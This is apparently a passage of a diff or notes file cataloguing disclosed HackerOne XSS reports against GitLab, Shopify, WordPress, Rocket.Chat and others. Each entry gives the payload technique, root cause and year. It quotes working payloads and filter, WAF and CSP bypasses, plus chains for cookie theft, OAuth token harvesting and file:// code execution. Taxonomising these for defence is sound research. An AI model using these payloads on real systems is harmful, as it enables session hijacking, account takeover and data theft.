-- **H1 #496973** — branch-name stored XSS via git client (UI blocks, git doesn't) → MR-review notification email (GitLab).
-- **H1 #497724** — `esc_url()` bypass via legacy `javascript%u003A` (Microsoft %u encoding converted to `&#58;` after sanitize).
-- **H1 #499030** — Marketo postMessage `indexOf(event.origin)===0` prefix check bypassed by registering `app-sj17.ma` (different TLD, same label).
-- **H1 #500436** — `?extcss=//attacker/x.css` → `document.createElement('link')` href=param, no origin check (remote CSS).
-- **H1 #508184** — GitLab project-import cache-field trust bypass: `note_html=<img onerror>` + `cached_markdown_version=917504` (CACHE_COMMONMARK_VERSION) voiding invalidation.
-- **H1 #509930** — `wp_targeted_link_rel()` attribute-position regex quote-injection → `<a title=" target='abc' rel= onmouseover=... ">` (BuddyPress).
-- **H1 #526325** — GitLab Wiki hierarchical-link scheme injection: slug=javascript + `[XSS](.alert(1);)` prefix expansion; `JavaScript::SubClassName.function` truncates to scheme.
-- **H1 #531042** — complementary-param gating: payload only fires when sibling params (`xtl_coupon_code`/`xtl_amount`) also populated.
-- **H1 #534450** — gnar.grammarly.com `/cookies?name=X&value=Y` setter/echo + `noscript`-only img reflection → HttpOnly cookie read.
-- **H1 #56779** — SEO store-grader reflects attacker `<img src>` attrs unescaped (scraped-content reflection).
-- **H1 #605915** — dynamic SVG template breakout `color=f00"/><g onload=...>`; CSP blocks JS but missing `form-action` → phishing form.
-- **H1 #631956** — Steam Panorama `<Label html="true">` raw HTML; `SteamOverlayAPI.OpenExternalBrowserURL("file://.../calc.exe")` via SourceMod → RCE.
-- **H1 #632017** — stored-XSS OAuth harvest: FB SDK `FB.login` steals accessToken+signedRequest; login-CSRF+logout-CSRF chain.
-- **H1 #633231** — WP `stripcslashes()` in `shortcode_parse_atts()` turns `\x3a`→`:` after `esc_url()` → admin re-save activates.
-- **H1 #662287** — RDoc `{<html>}[link]` image-link syntax skips attribute sanitization → full-page overlay + reverse tabnabbing.
-- **H1 #684544** — IDE/debugger watch-expression constant override (`get_datetime()` returns payload) fires on collaborator re-validate.
-- **H1 #685552** — Nextcloud Windows client renders server error body in privileged dialog → `<A HREF="file:///C:/.../calc.exe">` RCE.
-- **H1 #707720** — SyntaxHighlighter code-block autolinker `/\w+:\/\/[...]/g` no protocol allowlist → `[code]javascript://%0dalert(...)[/code]`.
-- **H1 #7121** — sanitizer anchored to first line only; leading `\r\n` bypass (`\r\n<script>alert(1);</script>`).
-- **H1 #716761** — high-hex `%80`–`%FF` byte between `%2522`/`%2520` survives WAF while `%7F` filtered.
-- **H1 #724153** — Rocket.Chat Desktop admin Home Body `<iframe src="file://c:/.../hosts" onload=alert(contentDocument.body.innerHTML)>` arbitrary file read.
-- **H1 #728001** — cookie NAME reflection (`zzz<script>...</script>=zzz;path=/;domain=.mil`) → XSS on Registration.aspx.
-- **H1 #735638** — AutoLinker+Markdown space-attr breakout + `Array.prototype[Symbol.hasInstance]=eval` instanceof gadget + `onanimationiteration`.
-- **H1 #745953** — CSS-escape in function name `u\72l(http://foo.com)` evades image-proxy URL filter.
-- **H1 #753971** — htmr React lib decodes entities via real-DOM innerHTML → `#&lt;img/src/onerror=alert('xss')&gt;` fires.
-- **H1 #755354** — Rails `<%= link_to 'Back', params[:back] %>` → `?back=javascript%3Aalert(boom)%3B` javascript: href.
-- **H1 #7919** — email-ingestion sink: email Subject `<img src=x onerror=...>` renders in inbox viewer (stored via email).
-- **H1 #809012** — notevil JS-eval sandbox escape: `Object.getOwnPropertyDescriptors(fn.__proto__).constructor.bind(...)` → `pop()` → Function ctor; RCE/XSS via react-schema-form `condition`.
-- **H1 #81736** — WP post-editor mXSS `<HTML xmlns: ><audio><audio src=wp onerror=alert(0X1)>` fires on HTML-tab→Visual-tab switch.
-- **H1 #831962** — sanitizer-tooltip SVG external load: `<svg><use xlink:href=".../xss.svg#xss"/>` + `<foreignObject><iframe srcdoc>` → XSS on hover (Firefox); MIME flip via CI artifacts.
-- **H1 #836649** — reference-redaction double-encode: `data-original` stores HTML-encoded content, redactor decodes on re-render; data-remote/data-type=script CSP bypass.
-- **H1 #84601** — `.test` extension passing `.html` reject → no Content-Type → MIME-sniff XSS; AppCache manifest → victim-persistent XSS.
-- **H1 #85488** — unicode-escape length-limit bypass: `</script><script src=/ñ.xyz>` (`ñ`→`\u00f1`, `/\u00f1` parses as `//u00f1` comment).
-- **H1 #862882** — user GTM container ID script sink `redditmedia.com/gtm/jail?id=GTM-<attacker>`; cookie-bomb DoS.
-- **H1 #87168** — URL param breaks server-generated share-button `onclick="window.open('...u=<URL>')"` → `?x=');alert(1)//`.
-- **H1 #87577** — stored username → Flash widget same-origin external SWF load.
-- **H1 #88508** — WebVTT subtitle upload → Flash player renders cue text as HTML → XSS on caption activation.
-- **H1 #88719** — VAST/VMAP `<tw:cta_open_url url="javascript:...">` → `$("<a target=_blank>").attr('href', ctaLink)`; `$.get(e)` no-datatype remote-JS.
-- **H1 #889041** — third-party ad lib `document.write` embeds page URL in JS string → `?term=#asdf'-alert(document.domain)-'asdf`.
-- **H1 #894518** — postMessage→React state: `{ast:{code:"<img onError={() => alert(...)} />"}}` rendered (Shopify Polaris).
-- **H1 #899964** — Electron RCE: overwrite `RegExp.prototype.test` + `shell.openExternal(file:///)` + `dispatchEvent(new Event('click'))`.
-- **H1 #91421** — swfupload.swf `buttonText=<a href="javascript:...">` HTML injection + `buttonAction=-120` + reload race past MouseClick.
-- **H1 #92111** — outbound email greets by name unescaped → `"><img src=c onerror=alert(1)>` in "Hi <name>" body.
-- **H1 #921635** — Cloud-Save settings API localStorage XSS; 30-char limit bypassed with `"><svg/onload=eval(\`'+URL)>` reading fragment.
-- **H1 #938683** — Froala code-view→rich-view re-parse sink: `<iframe srcdoc>` executes on switch back.
-- **H1 #949513** — Rails ActiveStorage ProxyController `?disposition=inline` serves SVG/HTML inline with no CSP; redirect→proxy rewrite.
-- **H1 #950190** — GitLab CI stored XSS: job/dependency NAMES in `.html_safe` build `failure_message`; `<iframe srcdoc>` fires despite CSP.
-- **H1 #95640** — JWPlayer `params[vars][logo][link]=data:text/html;base64,...` setup() var injection → clickable logo JS.
-- **H1 #96229** — `window.name` carrier past length limit: `<svg onload=eval(name)>` + attacker iframe sets name.
-- **H1 #963155** — Referer-gated download smuggling: `.torrent` only with Referer, else `.bat` → RCE/XSS on localhost.
-- **H1 #974271** — `[dailymotion id=x8oma9"><svg/onload=prompt(1)>]` media-embed shortcode param → stored XSS.
-- **H1 #97657** — legacy Java Applet `.class`/`.jar` served as `image/jpeg` → active content from trusted origin.
-- **H1 #979204** — `\uXXXX`-escape bypass of HTML-encoding in DOM element-creation flow.
-- **H1 #98012** — Cloudflare bypass via payload in param NAME: `'+document.write\`${unescape...}\`+'` in generated-demo JS.
-- **H1 #982291** — CSS octal-escape style bypass `url(cid://\00003c...)` → inject `<form>` + Stimulus `data-controller` CSRF auto-submit, no `<script>`.
-- **H1 #986386** — Wistia `?__proto__.innerHTML=` prototype pollution → `elem.fromObject` gadget XSS; CSP bypass via `*.cloudflare.com` angular.js in srcdoc `ng-csp` iframe.
-- **H1 #993670** — Brave iOS U2F postMessage (no origin check) → `version` param into `evaluateJavaScript` → UXSS on top frame.
-- **H1 #998398** — Swiftype `#__proto__[asd]=alert(1)` deparam-in-hash pollution → `$.each(config.install.hooks, eval)` gadget.
-- **H1 #819863** — PDF.js viewer XSS (CVE-2018-5158): crafted PDF executes JS in in-app viewer, Safari/Firefox only (not Chrome).
-- **H1 #988272** — `<svg><![CDATA[>` opening-construct mXSS breakout (foreign-content state mutation) vs `]]>`-closing escape; HEY email sanitizer evades on store.
+2. **CS Money — Blind XSS on image upload** (H1 #1010466 · [#1010466](https://hackerone.com/reports/1010466))
+    - Subclass: delivery via CSRF
+    - Payload: quote/space-free `String.fromCharCode` payload + `&#x20` spaces in `onerror`, delivered via CSRF, fires in support chat.
+    - Root cause: state-changing input reflected with no CSRF token/origin check and no output encoding on the echoed value
+    - Year: 2020
+
+3. **Shopify — Self xss in product reviews** (H1 #1029668 · [#1029668](https://hackerone.com/reports/1029668))
+    - Subclass: stored XSS
+    - Payload: client-side `type=email`→`type=text` validation bypass → stored XSS in email field.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2020
+
+4. **Rocket.Chat — CSS Injection in Message Avatar** (H1 #1031613 · [#1031613](https://hackerone.com/reports/1031613))
+    - Subclass: CSS injection / CSS-baked UI redressing
+    - Payload: CSS injection style-breakout overlays 2FA dialog to phish tokens (UI redressing, no JS).
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+5. **Automattic — XSS Reflected POST-Based on update/tumblr2/{$id}** (H1 #1040639 · [#1040639](https://hackerone.com/reports/1040639))
+    - Subclass: reflected/stored XSS
+    - Payload: `\x3c`/`\x3e` hex-escape multi-context polyglot closing textarea+script+comment.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+6. **Automattic — Stored XSS in wordpress.com** (H1 #1054526 · [#1054526](https://hackerone.com/reports/1054526))
+    - Subclass: raw-text element breakout (<noscript>)
+    - Payload: `<noscript>` breakout: `</noscript>` honored inside noscript raw-text → live `<img>`.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+7. **Shopify — many xss in widgets.shopifyapps.com** (H1 #105659 · [#105659](https://hackerone.com/reports/105659))
+    - Subclass: CSS injection / CSS-baked UI redressing
+    - Payload: legacy CSS `expression(alert(1))` injection in style params (IE≤10).
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2015
+
+8. **GitLab — Stored XSS in repository file viewer** (H1 #1072868 · [#1072868](https://hackerone.com/reports/1072868))
+    - Subclass: CSP bypass / misconfiguration
+    - Payload: swagger-ui on old DOMPurify; Rails UJS `data-remote="true" data-type="script"` CSP-bypass gadget; `?url=` loads remote openapi.yaml.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2021
+
+9. **Insulet Corporation — DOM XSS on www.omnipod.com/freedom/birthdate-confirmation and www.omnipod.com/pif/thanks-fre…** (H1 #1073725 · [#1073725](https://hackerone.com/reports/1073725))
+    - Subclass: DOM XSS (document.write sink)
+    - Payload: `document.write` iframe-`src` concat with fragment smuggling `&#'onload='alert(...)`.
+    - Root cause: client-side sink writes attacker-controlled text into live DOM/JS with no validation or output encoding
+    - Year: 2021
+
+10. **U.S. Dept Of Defense — Chain of ESI Injection & Reflected XSS leading to Account Takeover on [███]** (H1 #1073780 · [#1073780](https://hackerone.com/reports/1073780))
+    - Subclass: ESI (edge-side include) injection
+    - Payload: ESI injection `<esi:vars>$(HTTP_HEADER{Cookie})</esi:vars>` dumps HttpOnly cookies.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+11. **Superhuman (formerly Grammarly) — Config override using non-validated query parameter allows at least reflected XSS by injecti…** (H1 #1082847 · [#1082847](https://hackerone.com/reports/1082847))
+    - Subclass: reflected/stored XSS
+    - Payload: `?config={...}` JSON client-config injection; unvalidated `Partial<{}>` props overwritten with `javascript:`.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+12. **Revive Adserver — Reflected XSS on /admin/stats.php** (H1 #1083376 · [#1083376](https://hackerone.com/reports/1083376))
+    - Subclass: reflected/stored XSS
+    - Payload: hidden-input reflection + `accesskey=X onclick=alert(1)` low-interaction trigger.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+13. **Acronis — Stored XSS in profile page** (H1 #1084183 · [#1084183](https://hackerone.com/reports/1084183))
+    - Subclass: stored XSS
+    - Payload: unknown-tag sanitizer bypass in stored signature: `<xss onmouseover="alert(1)">`.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2021
+
+14. **GitLab — Stored-XSS on wiki pages** (H1 #1087061 · [#1087061](https://hackerone.com/reports/1087061))
+    - Subclass: reflected/stored XSS
+    - Payload: git `author_email` → `.html_safe` wiki `author_url` href with `onanimationstart` handler.
+    - Root cause: stored field rendered with `.html_safe` / `v-safe-html` with no output encoding; attacker value survives into executable markup
+    - Year: 2021
+
+15. **Rocket.Chat — Blind XSS** (H1 #1091118 · [#1091118](https://hackerone.com/reports/1091118))
+    - Subclass: blind stored XSS
+    - Payload: blind XSS `autofocus onfocus=eval(atob(this.id))` self-referencing base64, fires in livechat.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+16. **U.S. Dept Of Defense — Self stored Xss + Login Csrf** (H1 #1092678 · [#1092678](https://hackerone.com/reports/1092678))
+    - Subclass: delivery via CSRF
+    - Payload: login-CSRF chain: self-XSS in username fires when CSRF forces victim into attacker's account.
+    - Root cause: state-changing input reflected with no CSRF token/origin check and no output encoding on the echoed value
+    - Year: 2021
+
+17. **Automattic — Reflected XSS due to vulnerable version of sockjs** (H1 #1100326 · [#1100326](https://hackerone.com/reports/1100326))
+    - Subclass: reflected XSS
+    - Payload: sockjs `htmlfile` transport reflected XSS `/sock/1/0/0/0/htmlfile?c=alert('XSS')//`.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+18. **GitLab — Stored DOM XSS via Mermaid chart** (H1 #1103258 · [#1103258](https://hackerone.com/reports/1103258))
+    - Subclass: markup-engine (mermaid/diagram directive injection)
+    - Payload: Mermaid `%%{init:...}%%` directive injection escaping into `<style>` innerHTML (stored).
+    - Root cause: client-side sink writes attacker-controlled text into live DOM/JS with no validation or output encoding
+    - Year: 2021
+
+19. **DuckDuckGo — Reflected/Stored XSS on duckduckgo.com** (H1 #1110229 · [#1110229](https://hackerone.com/reports/1110229))
+    - Subclass: stored XSS
+    - Payload: search-engine snippet-rendering stored XSS (planted third-party HTML fires on DDG origin).
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+20. **Automattic — XSS at www.woothemes.com** (H1 #111365 · [#111365](https://hackerone.com/reports/111365))
+    - Subclass: reflected/stored XSS
+    - Payload: `<form action>` attribute sink via open redirect to defeat query-string encoding.
+    - Root cause: client-side sink writes attacker-controlled text into live DOM/JS with no validation or output encoding
+    - Year: 2016
+
+21. **Rocket.Chat — Post-Auth Stored XSS with User Interaction leads to Remote Code Execution** (H1 #1132202 · [#1132202](https://hackerone.com/reports/1132202))
+    - Subclass: DOM XSS
+    - Payload: toastr DOM sink via unescaped API `message`/`title`; `extraData` object-merge → admin ATO → RCE.
+    - Root cause: client-side sink writes attacker-controlled text into live DOM/JS with no validation or output encoding
+    - Year: 2021
+
+22. **U.S. Dept Of Defense — Reflected XSS through clickjacking at https://████** (H1 #1149144 · [#1149144](https://hackerone.com/reports/1149144))
+    - Subclass: reflected/stored XSS
+    - Payload: SSRF-render XSS: server fetches attacker URL, renders its path into response.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+23. **Eternal — XSS via modified Zomato widget (res_search_widget.php)** (H1 #115402 · [#115402](https://hackerone.com/reports/115402))
+    - Subclass: reflected/stored XSS
+    - Payload: widget/embed iframe delivery; multi-closer `"}');alert(1);console.log('` JS-context break.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2016
+
+24. **Stripo Inc — Bypassing Content-Security-Policy leads to open-redirect and iframe xss** (H1 #1166766 · [#1166766](https://hackerone.com/reports/1166766))
+    - Subclass: CSP bypass / misconfiguration
+    - Payload: CSP `frame-src` whitelisting attacker-registrable `*.firebaseapp.com` → iframe injection.
+    - Root cause: CSP scope or whitelist is too broad/absent; attacker value reaches an execute-context
+    - Year: 2021
+
+25. **Acronis — Reflected Cross Site Scripting at http://www.grouplogic.com/files/glidownload/verify3.asp [U…** (H1 #1167034 · [#1167034](https://hackerone.com/reports/1167034))
+    - Subclass: reflected/stored XSS
+    - Payload: octal-escape alphabet-free JS bypass of uppercase-normalization WAFs.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2021
+
+26. **Brave Software — XSS on Brave Today through custom RSS feed** (H1 #1184379 · [#1184379](https://hackerone.com/reports/1184379))
+    - Subclass: RSS feed-reader injection
+    - Payload: RSS feed reader `<link rel="alternate" href="javascript:...">` fires on privileged localhost chrome.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+27. **Revive Adserver — Reflected XSS on /admin/stats.php** (H1 #1187820 · [#1187820](https://hackerone.com/reports/1187820))
+    - Subclass: reflected/stored XSS
+    - Payload: accesskey `onclick` XSS on Revive-Adserver `statsBreakdown`; sibling-param partial-patch bypass.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2021
+
+28. **X / xAI — Tweet Deck XSS- Persistent- Group DM name** (H1 #119022 · [#119022](https://hackerone.com/reports/119022))
+    - Subclass: reflected/stored XSS
+    - Payload: length-limit bypass: `<script>alert(1);//` split across 9-char DM group names.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2016
+
+29. **GitLab — Clipboard DOM-based XSS** (H1 #1196958 · [#1196958](https://hackerone.com/reports/1196958))
+    - Subclass: DOM XSS
+    - Payload: clipboard DOM XSS: custom MIME `text/x-gfm-html` set on copy → pasted into `div.innerHTML`.
+    - Root cause: client-side sink writes attacker-controlled text into live DOM/JS with no validation or output encoding
+    - Year: 2021
+
+30. **Drugs.com — XSS: Reflected** (H1 #1211148 · [#1211148](https://hackerone.com/reports/1211148))
+    - Subclass: DOM XSS (document.write sink)
+    - Payload: split-token attribute reconstruction via `document.write` template literal; pad input to force non-empty result set.
+    - Root cause: client-side sink writes attacker-controlled text into live DOM/JS with no validation or output encoding
+    - Year: 2021
+
+31. **GitLab — Stored XSS in markdown via the DesignReferenceFilter** (H1 #1212067 · [#1212067](https://hackerone.com/reports/1212067))
+    - Subclass: CSP bypass / misconfiguration
+    - Payload: multipart `filename*=ASCII-8BIT''...%22...` quote/class bypass of upload sanitizer → `<a href>` breakout; `apis.google.com/complete/search?callback=setTimeout` JSONP CSP gadget.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2021
+
+32. **GitLab — Stored XSS in Mermaid when viewing Markdown files** (H1 #1212822 · [#1212822](https://hackerone.com/reports/1212822))
+    - Subclass: markup-engine (mermaid/diagram directive injection)
+    - Payload: Mermaid `"false"` type-confusion past `=== 'false'` sanitize check; CSP `'self'` bypass via same-origin pipeline artifact loaded in `iframe srcdoc`.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2021
+
+33. **Shopify — XSS on hardware.shopify.com** (H1 #123125 · [#123125](https://hackerone.com/reports/123125))
+    - Subclass: reflected/stored XSS
+    - Payload: nested-array parameter injection `properties[builder_id][onmouseover]` rendered as HTML attribute.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2016
+
+34. **Urban Dictionary — CSRF to Reflected XSS at echo.urbandictionary.biz via spoofing content type** (H1 #1237321 · [#1237321](https://hackerone.com/reports/1237321))
+    - Subclass: delivery via CSRF
+    - Payload: POST body echoed on any `.html` path; `enctype="text/plain"` CSRF with CRLF+`<script>` in input name.
+    - Root cause: state-changing input reflected with no CSRF token/origin check and no output encoding on the echoed value
+    - Year: 2021
+
+35. **WordPress — wp-embed XSS on Safari** (H1 #1238528 · [#1238528](https://hackerone.com/reports/1238528))
+    - Subclass: postMessage handler (missing origin check)
+    - Payload: Safari-only postMessage host-check bypass via non-empty `a.host` for `javascript:` scheme.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2021
+
+36. **Imgur — XSS via React element spoofing** (H1 #124277 · [#124277](https://hackerone.com/reports/124277))
+    - Subclass: React element / dangerouslySetInnerHTML (param pollution)
+    - Payload: React XSS via `?error[props][dangerouslySetInnerHTML][__html]` param pollution.
+    - Root cause: client-side sink writes attacker-controlled text into live DOM/JS with no validation or output encoding
+    - Year: 2016
+
+37. **Acronis — CSS Injection via Client Side Path Traversal + Open Redirect leads to personal data exfiltra…** (H1 #1245165 · [#1245165](https://hackerone.com/reports/1245165))
+    - Subclass: reflected/stored XSS
+    - Payload: Relative Path Overwrite CSS exfil: `color_scheme=../` traversal → OAuth `state=` open redirect → same-origin CSS load.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+38. **Uber — Reflected XSS on developer.uber.com via Angular template injection** (H1 #125027 · [#125027](https://hackerone.com/reports/125027))
+    - Subclass: client-side template injection (CSTI) / Angular
+    - Payload: Angular CSTI detection `{{7*7}}` + sandbox escape via `constructor` chain.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2016
+
+39. **U.S. Dept Of Defense — XSS on https://████/ via ███████ parameter** (H1 #1251868 · [#1251868](https://hackerone.com/reports/1251868))
+    - Subclass: reflected/stored XSS
+    - Payload: WAF bypass via tag-removal reassembly: `o<br>nfocus` rejoin to `onfocus`.
+    - Root cause: filter/sanitizer gap: the payload defeats the listed check and is echoed unencoded
+    - Year: 2021
+
+40. **U.S. Dept Of Defense — XSS Reflect to POST █████** (H1 #1003433 · [#1003433](https://hackerone.com/reports/1003433))
+    - Subclass: reflected/stored XSS
+    - Payload: comment-based attribute breakout `"<!--><Svg OnLoad=(confirm)(1)<!--` (trailing unclosed comment swallows tail).
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+41. **Automattic — XSS Reflected POST-Based** (H1 #1040533 · [#1040533](https://hackerone.com/reports/1040533))
+    - Subclass: reflected/stored XSS
+    - Payload: `azertyuiop<<><img...>` leading-`<<>` prefix forces tag parse past `<` stripping.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+42. **Automattic — XSS on codex.wordpress.org** (H1 #104559 · [#104559](https://hackerone.com/reports/104559))
+    - Subclass: reflected/stored XSS
+    - Payload: `f=xss#<body\t onload=confirm(String.fromCharCode(...))>` tab-as-space + fragment + fromCharCode.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2015
+
+43. **Imgur — xss reflected on imgur.com** (H1 #1058427 · [#1058427](https://hackerone.com/reports/1058427))
+    - Subclass: reflected/stored XSS
+    - Payload: `redirect_url` in POST JSON gifting API → `javascript:` on browser-open.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2020
+
+44. **Shopify — Strored Cross Site Scripting** (H1 #106636 · [#106636](https://hackerone.com/reports/106636))
+    - Subclass: delivery via CSRF
+    - Payload: `javascript:... //http://valid-url` multipart CSRF to cart `properties[Artwork file]`.
+    - Root cause: state-changing input reflected with no CSRF token/origin check and no output encoding on the echoed value
+    - Year: 2015
+
+45. **Shopify — XSS on hardware.shopify.com** (H1 #116006 · [#116006](https://hackerone.com/reports/116006))
+    - Subclass: reflected/stored XSS
+    - Payload: Shopify cart `properties[builder_id]` JS-string breakout.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2016
+
+46. **U.S. Dept Of Defense — Reflected XSS through ClickJacking** (H1 #1171403 · [#1171403](https://hackerone.com/reports/1171403))
+    - Subclass: delivery via clickjacking/framing
+    - Payload: clickjacking chain for interaction-dependent reflected XSS via transparent iframe + identical background.
+    - Root cause: interaction-dependent reflected value gated only by a click, made deliverable via framing
+    - Year: 2021
+
+47. **GitLab — Markdown based stored XSS (IE only)** (H1 #118024 · [#118024](https://hackerone.com/reports/118024))
+    - Subclass: reflected/stored XSS
+    - Payload: markdown `[clickme](vbscript:...)` fires in IE compat mode; IE prompts user to enable compat mode (social-engineering nuance).
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2016
+
+48. **MTN Group — XSS: Reflected** (H1 #1183336 · [#1183336](https://hackerone.com/reports/1183336))
+    - Subclass: reflected/stored XSS
+    - Payload: `</script><script>` breakout inside script string; tag-name obfuscation `scr\aaa`.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+49. **Shopify — xss in the all widgets of shopifyapps.com** (H1 #119250 · [#119250](https://hackerone.com/reports/119250))
+    - Subclass: CSS injection / CSS-baked UI redressing
+    - Payload: CSS `expression()` via `padding=}%0a{}*{x:expression(alert(1))}%0a{`.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2016
+
+50. **GitLab — XSS by clicking Jira's link** (H1 #1194254 · [#1194254](https://hackerone.com/reports/1194254))
+    - Subclass: reflected/stored XSS
+    - Payload: `return_to=javascript:alert(location)` executes in Safari only (not Chrome/Firefox).
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+51. **X / xAI — DOMXSS in Tweetdeck** (H1 #119471 · [#119471](https://hackerone.com/reports/119471))
+    - Subclass: reflected/stored XSS
+    - Payload: jQuery `$(n.getMainTweet().source).attr("href")` selector-to-node sink.
+    - Root cause: client-side sink writes attacker-controlled text into live DOM/JS with no validation or output encoding
+    - Year: 2016
+
+52. **U.S. Dept Of Defense — Reflected Cross-Site Scripting Vulnerability** (H1 #1196989 · [#1196989](https://hackerone.com/reports/1196989))
+    - Subclass: reflected/stored XSS
+    - Payload: `href="j%0A%0Davascript:confirm(1)"` CRLF-in-scheme.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+53. **GitLab — Stored XSS in custom emoji** (H1 #1198517 · [#1198517](https://hackerone.com/reports/1198517))
+    - Subclass: stored XSS
+    - Payload: GitLab custom emoji `:name:` unescaped `src` → `onerror` stored XSS.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+54. **Mattermost — Mattermost Server OAuth Flow Cross-Site Scripting** (H1 #1216203 · [#1216203](https://hackerone.com/reports/1216203))
+    - Subclass: reflected/stored XSS
+    - Payload: OAuth error-branch reflection: `redirect_to` into mobile error page `<a href>`.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+55. **Sifchain — Cross-site Scripting (XSS) possible  at https://sifchain.finance// via CVE-2019-8331 exploit…** (H1 #1218173 · [#1218173](https://hackerone.com/reports/1218173))
+    - Subclass: reflected/stored XSS
+    - Payload: Bootstrap <3.4.1/4.0.0–4.3.0 `data-template`/`data-content` XSS (CVE-2019-8331).
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+56. **Meredith — Shop - Reflected  XSS  With  Clickjacking Leads to Steal User's Cookie  In Two Domain** (H1 #1221942 · [#1221942](https://hackerone.com/reports/1221942))
+    - Subclass: delivery via clickjacking/framing
+    - Payload: reflected XSS + missing X-Frame-Options → clickjacking PoC; `?s=`)</script><script>alert(document.cookie)</script>`.
+    - Root cause: interaction-dependent reflected value gated only by a click, made deliverable via framing
+    - Year: 2021
+
+57. **U.S. Dept Of Defense — XSS Reflected - ███** (H1 #1223575 · [#1223575](https://hackerone.com/reports/1223575))
+    - Subclass: reflected/stored XSS
+    - Payload: Telerik `ReportViewer.axd?optype=Parameters&bgColor=` attribute injection.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+58. **Shopify — Stored XSS in https://checkout.shopify.com/** (H1 #122849 · [#122849](https://hackerone.com/reports/122849))
+    - Subclass: stored XSS
+    - Payload: `javascript:...//https://cdn.shopify.com/...` stored in artwork URL-upload field.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2016
+
+59. **HackerOne — Possible XSS** (H1 #123278 · [#123278](https://hackerone.com/reports/123278))
+    - Subclass: reverse tabnabbing (rel=noopener omitted)
+    - Payload: kramdown `{:target="_blank"}` → reverse tabnabbing (missing rel=noopener).
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2016
+
+60. **U.S. Dept Of Defense — ███████ - XSS - CVE-2020-3580** (H1 #1243650 · [#1243650](https://hackerone.com/reports/1243650))
+    - Subclass: reflected/stored XSS
+    - Payload: Cisco ASA CVE-2020-3580 POST-XSS: `POST /+CSCOE+/saml/sp/acs?tgname=a` + `SAMLResponse="><svg/onload=...>`.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2021
+
+61. **Shopify — Stored XSS via "Free Shipping" option (Discounts)** (H1 #124429 · [#124429](https://hackerone.com/reports/124429))
+    - Subclass: stored XSS
+    - Payload: tamper `discount[applies_to_resource]=customer_saved_search` + `applies_to_id` to force render of stored XSS.
+    - Root cause: sink lacks server-side output encoding; the echoed value is not escaped in the context where the browser executes it
+    - Year: 2016
+
+62. **MTN Group — XSS at http://nextapps.mtnonline.com/search/suggest/q/{xss payload}** (H1 #1244722 · [#1244722](https://hackerone.com/reports/1244722))
+    - Subclass: reflected/stored XSS
+    - Payload: XSS in URL path segments, not just params: `/search/suggest/q/xss<img src=x onerror=alert()>1337`.
